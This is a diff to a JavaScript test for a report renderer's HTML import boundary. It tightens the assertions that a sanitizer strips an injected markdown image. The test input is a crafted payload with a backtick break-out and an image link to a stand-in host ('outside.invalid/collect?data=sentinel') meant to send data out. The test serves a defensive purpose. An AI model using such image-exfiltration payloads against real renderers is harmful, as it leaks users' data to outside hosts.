@@ -294,8 +294,9 @@ describe("report HTML import boundary", () => {
     vi.stubEnv("GH_AW_SAFE_OUTPUTS_URLS", policy);
     const source = '<img alt="`" width="120" src="https://github.com/i.png">![payload](https://outside.invalid/collect?data=sentinel)`';
     const body = renderReport(parse(sanitizeContent(source))).body;
-    expect(body).toContain(policy === "allowed-or-code-region" ? "image unavailable: URL must use an allowed HTTPS domain" : "outside.invalid/redacted");
+    expect(body).toContain("image unavailable: URL must use an allowed HTTPS domain");
     expect(body).not.toContain("https://outside.invalid");
+    expect(body).not.toContain("data=sentinel");
     const walker = new Parser().parse(body).walker();
     let event;
     while ((event = walker.next())) {
